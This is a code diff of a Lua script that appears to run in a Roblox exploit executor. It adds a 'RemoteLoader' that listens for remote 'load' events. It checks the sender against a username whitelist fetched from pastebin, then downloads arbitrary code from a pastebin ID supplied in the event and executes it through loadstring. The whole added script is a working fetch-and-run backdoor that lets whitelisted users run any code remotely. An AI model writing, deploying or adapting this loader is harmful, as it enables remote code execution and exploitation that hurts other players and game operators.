@@ -1,3 +1,5 @@
+
+--[[
 local Players = game:GetService("Players")
 local bus = (getgenv and getgenv().Remote) or _G.Remote
 if not bus then return end
@@ -29,3 +31,176 @@ bus.Event:Connect(function(p)
 		if fn then pcall(fn) end
 	end)
 end)
+
+]]
+
+local Players = game:GetService("Players")
+local bus = (getgenv and getgenv().Remote) or _G.Remote
+
+local DEBUG = true
+local TAG = "[RemoteLoader]"
+
+local function log(...)
+	if DEBUG then
+		print(TAG, ...)
+	end
+end
+
+local function warnLog(...)
+	warn(TAG, ...)
+end
+
+log("Initializing...")
+
+if not bus then
+	warnLog("Remote bus not found. Aborting.")
+	return
+end
+
+if not bus.Event then
+	warnLog("Remote bus has no Event.")
+	return
+end
+
+log("Remote bus found:", bus)
+
+local function inServer(name)
+	name = tostring(name):lower()
+
+	log("Checking server player:", name)
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		if p.Name:lower() == name then
+			log("Player found in server:", p.Name)
+			return true
+		end
+	end
+
+	log("Player NOT found in server:", name)
+	return false
+end
+
+local function inList(name)
+	name = tostring(name):lower()
+
+	log("Fetching username whitelist...")
+
+	local ok, raw = pcall(function()
+		return game:HttpGet("https://pastebin.com/raw/bad141Vc")
+	end)
+
+	if not ok then
+		warnLog("Whitelist HTTP request failed:", raw)
+		return false
+	end
+
+	if type(raw) ~= "string" then
+		warnLog("Invalid whitelist response:", typeof(raw))
+		return false
+	end
+
+	log("Whitelist downloaded. Length:", #raw)
+
+	for line in raw:gmatch("[^\r\n]+") do
+		local entry = line:match("^%s*(.-)%s*$")
+
+		if entry:lower() == name then
+			log("Whitelist match:", entry)
+			return true
+		end
+	end
+
+	log("Username not whitelisted:", name)
+	return false
+end
+
+bus.Event:Connect(function(p)
+	log("Remote event received")
+
+	local success, err = pcall(function()
+		if type(p) ~= "table" then
+			warnLog("Invalid payload type:", typeof(p))
+			return
+		end
+
+		log("Payload event:", p.event)
+		log("Payload username:", p.username)
+
+		if p.event ~= "load" then
+			log("Ignored event:", p.event)
+			return
+		end
+
+		local u = p.username
+		local id = p.args and p.args[1]
+
+		log("Username:", u)
+		log("Pastebin ID:", id)
+
+		if not u or not id then
+			warnLog("Missing username or Pastebin ID")
+			return
+		end
+
+		if not inServer(u) then
+			log("Rejected: player not in server")
+			return
+		end
+
+		if not inList(u) then
+			log("Rejected: username not whitelisted")
+			return
+		end
+
+		local url = "https://pastebin.com/raw/" .. tostring(id)
+
+		log("Downloading script:", url)
+
+		local ok, code = pcall(function()
+			return game:HttpGet(url)
+		end)
+
+		if not ok then
+			warnLog("Script download failed:", code)
+			return
+		end
+
+		if type(code) ~= "string" then
+			warnLog("Invalid script response:", typeof(code))
+			return
+		end
+
+		log("Script downloaded. Length:", #code)
+
+		if #code == 0 then
+			warnLog("Downloaded script is empty")
+			return
+		end
+
+		log("Compiling script...")
+
+		local fn, compileError = loadstring(code)
+
+		if not fn then
+			warnLog("Compilation failed:", compileError)
+			return
+		end
+
+		log("Compilation successful. Executing...")
+
+		local executed, runtimeError = pcall(fn)
+
+		if not executed then
+			warnLog("Runtime error:", runtimeError)
+			return
+		end
+
+		log("Script executed successfully")
+	end)
+
+	if not success then
+		warnLog("Unexpected handler error:", err)
+	end
+end)
+
+log("Listening for Remote.Event")
